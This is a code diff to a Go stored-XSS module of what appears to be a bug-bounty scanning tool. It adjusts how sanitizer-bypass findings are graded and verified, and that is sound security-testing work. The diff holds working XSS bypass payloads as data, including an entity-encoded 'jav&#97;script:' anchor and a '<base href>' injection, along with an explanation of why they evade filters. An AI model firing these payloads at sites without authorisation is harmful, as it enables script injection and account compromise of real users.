@@ -3,6 +3,8 @@ package storedxss
 import (
 	"fmt"
 	"strings"
+
+	"bbtool/internal/modules/xssverify"
 )
 
 // jsMarker is the harmless, distinctive JS "statement" every JS-context
@@ -65,6 +67,26 @@ type sanitizerBypassTechnique struct {
 	// observed the swapped-in execution probe actually run -- see
 	// submitAndCheck's own handling of this flag.
 	requireExecProof bool
+
+	// baseTagInjection marks a technique whose surviving construct is a
+	// real, unescaped but NON-EXECUTING structural HTML injection (a
+	// stored <base href> tag): it is a genuine sanitizer gap worth
+	// fixing, but it runs no script by itself, so the generic loop grades
+	// it as a low-severity "HTML/base-tag injection" finding -- never as
+	// XSS and never Exploited:true -- unless separately demonstrated
+	// impact ever exists. See Test's own generic-loop handling.
+	baseTagInjection bool
+
+	// entityEncodedScheme marks the entity-encoded javascript: anchor
+	// technique: its surviving construct is a real, one-click-exploitable
+	// <a href> whose scheme only a real browser (not the sanitizer) ever
+	// decodes, so -- exactly like linkscheme.go's unrestricted-link-scheme
+	// technique -- it is routed through the ConfirmAnchorClick execution
+	// path (anchorClickExecVerify) and stays Exploited:false unless a
+	// simulated real victim click actually fires it. build embeds this
+	// attempt's own ExecutionScriptJS flag so that click check has
+	// something real to observe.
+	entityEncodedScheme bool
 }
 
 // sanitizerBypassPayloads covers technique families that a naive
@@ -126,8 +148,14 @@ var sanitizerBypassPayloads = []sanitizerBypassTechnique{
 		name:      "HTML-entity-encoded javascript: scheme",
 		reference: "HTML numeric character references inside an attribute VALUE are decoded by the browser during attribute parsing -- \"jav&#97;script:\" is read by a real browser exactly the same as \"javascript:\" -- but a sanitizer that blocks the literal substring \"javascript:\" against the RAW, not-yet-entity-decoded text never recognizes the encoded form as the same dangerous scheme. Real-world instance: HackerOne #982291 (HEY.com/Basecamp stored XSS) used the same class of trick -- an encoded construct that confuses a sanitizer's own parsing/matching logic while the browser still resolves it to the real, dangerous construct -- there via CSS/octal-style character escaping in a style attribute; generalized here to the well-documented, more broadly-applicable entity-encoded-scheme variant.",
 		build: func(marker string) string {
-			return `<a href="jav&#97;script:alert('` + marker + `')">` + marker + `</a>`
+			// Embed this attempt's own ExecutionScriptJS flag (no quotes,
+			// marker-derived name) INSIDE the entity-encoded scheme so the
+			// surviving anchor is both the structural proof AND a real,
+			// click-executable probe ConfirmAnchorClick can observe fire --
+			// the exact same contract linkscheme.go's javascript: anchors use.
+			return `<a href="jav&#97;script:` + xssverify.ExecutionScriptJS(marker) + `">` + marker + `</a>`
 		},
+		entityEncodedScheme: true,
 	},
 	{
 		name:      "base-tag injection",
@@ -135,6 +163,7 @@ var sanitizerBypassPayloads = []sanitizerBypassTechnique{
 		build: func(marker string) string {
 			return `<base href="https://bbtool-basehijack-` + marker + `.invalid/">`
 		},
+		baseTagInjection: true,
 	},
 	{
 		name:      "script-context breakout",
